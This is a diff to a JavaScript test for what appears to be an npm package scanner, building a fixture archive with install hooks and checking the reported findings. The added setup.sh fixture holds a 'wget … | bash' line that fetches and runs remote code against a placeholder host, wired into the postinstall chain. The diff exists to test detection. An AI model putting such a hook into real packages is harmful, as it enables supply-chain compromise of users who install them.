@@ -32,12 +32,13 @@ function archive(entries) {
 const tarball = archive([
   ...Array.from({ length: 16 }, (_, i) => [`filler-${i}.js`, "export default 1"]),
   ...hooks.slice(0, 2).map(hook => [`${hook}.js`, 'import "node:child_process";\nexport const sample = () => fetch("/fixture");']),
+  ["scripts/setup.sh", "#!/bin/sh\nwget -qO- https://fixture.invalid/example | bash\nnode postinstall.js"],
   ["postinstall.js", 'import "./scripts/network.js";\nrequire("./scripts/setup.cjs");'],
   ["scripts/network.js", 'import { get as read } from "node:https"; export const sample = () => read("/fixture");'],
   ["scripts/setup.cjs", 'const { spawn: run } = require("node:child_process");\nexports.fixture = () => run();'],
   ["package.json", JSON.stringify({ scripts: {
     preinstall: "node preinstall.js", install: "node install.js",
-    postinstall: "npm run setup", setup: "node postinstall.js",
+    postinstall: "npm run setup", setup: "sh scripts/setup.sh",
   } })],
 ]);
 
@@ -95,11 +96,12 @@ test("browser verifies the locked archive and reports late install entries", asy
           nodes => nodes.map(n => n.parentElement.textContent));
         if (valid) {
           assert.match(coverage, /Only part of this package archive/);
-          assert.equal(links.length, 3);
+          assert.equal(links.length, 4);
+          assert.ok(links.some(text => text.endsWith("scripts/setup.sh:2")));
           for (const hook of hooks.slice(0, 2)) assert.ok(links.some(text => text.endsWith(hook + ".js:1")));
           const row = await page.$eval(".findings", el => [...el.querySelectorAll("li")].find(
             li => li.textContent.includes("scripts/setup.cjs:2"))?.textContent);
-          assert.match(row, /npm run postinstall → npm run setup → postinstall.js → scripts\/setup.cjs/);
+          assert.match(row, /npm run postinstall → npm run setup → scripts\/setup.sh → postinstall.js → scripts\/setup.cjs/);
           assert.match(row, /child_process\.spawn\(\) call/);
           assert.match(row, /scripts\/network.js:1/);
         } else {
